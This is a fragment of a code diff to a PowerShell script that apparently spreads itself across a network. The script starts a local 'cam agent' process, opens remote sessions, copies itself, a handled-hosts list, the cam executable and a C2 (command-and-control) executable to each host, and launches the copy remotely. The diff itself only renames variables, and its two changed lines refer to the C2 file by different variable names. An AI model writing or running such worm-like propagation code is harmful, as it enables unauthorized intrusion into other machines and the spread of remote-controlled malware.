@@ -127,7 +127,6 @@ try {
     $handledHostListPath = "$sharePath\handledHosts.txt"
     $handledHostsList    = @()
 
-
     # Start local cam agent
     Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{
         CommandLine = $camPath
@@ -292,7 +291,7 @@ try {
             fileTransfer -session $session -sourcePath $selfPath -name $name
             fileTransfer -session $session -sourcePath $handledHostListPath -name "handledHosts.txt"
             fileTransfer -session $session -sourcePath $camPath -name $camExeName
-            fileTransfer -session $session -sourcePath $afterRunC2Path -name $afterRunC2ExeName
+            fileTransfer -session $session -sourcePath $camAfterRunC2Path -name $C2ExeName
 
             # Start the copy on remote
             Invoke-Command -Session $session -ScriptBlock {
@@ -395,7 +394,7 @@ try {
                 fileTransfer -session $session -sourcePath $selfPath -name $name
                 fileTransfer -session $session -sourcePath $handledHostListPath -name "handledHosts.txt"
                 fileTransfer -session $session -sourcePath $camPath -name $camExeName
-                fileTransfer -session $session -sourcePath $afterRunC2Path -name $afterRunC2ExeName
+                fileTransfer -session $session -sourcePath $afterRunC2Path -name $C2ExeName
 
                 Invoke-Command -Session $session -ScriptBlock {
                     $localFolder = "C:\rep_dir_$env:COMPUTERNAME"
